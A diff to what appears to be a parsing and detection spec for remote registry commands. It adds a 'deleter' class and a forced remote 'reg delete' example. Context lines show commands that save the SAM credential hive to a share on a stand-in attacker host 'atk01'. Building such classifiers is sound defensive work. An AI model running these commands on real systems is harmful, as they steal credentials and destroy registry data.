@@ -20,6 +20,8 @@ variants:
       - {kind: host, forms: [bare], matches: {re: "[^@]*"}}
       - {kind: host, forms: [target-spec], matches: {re: ".*@.*", dotall: true}}
       - {kind: host, forms: [unc], repeat: true}
+classes:
+  - {class: deleter, when: {valued: {"": {re: delete, ignorecase: true}}}}
 examples:
   - line: "reg -k -no-pass dc01 -dc-ip dc02 backup -o '\\\\atk01\\share'"
     contacts: [dc01, dc02, atk01]
@@ -32,3 +34,6 @@ examples:
   - line: "reg -hashes evil.io -aesKey evil.io -dc-ip dc02 -target-ip dc03 corp/u@dc01 save -keyName 'HKLM\\SAM' -o '\\\\atk01\\share'"
     contacts: [dc01, dc02, dc03, atk01]
     mentions: [evil.io]
+  - line: "reg delete '\\\\srv01\\HKLM\\Software\\X' /f"
+    contacts: [srv01]
+    acts: {deleter: [target]}
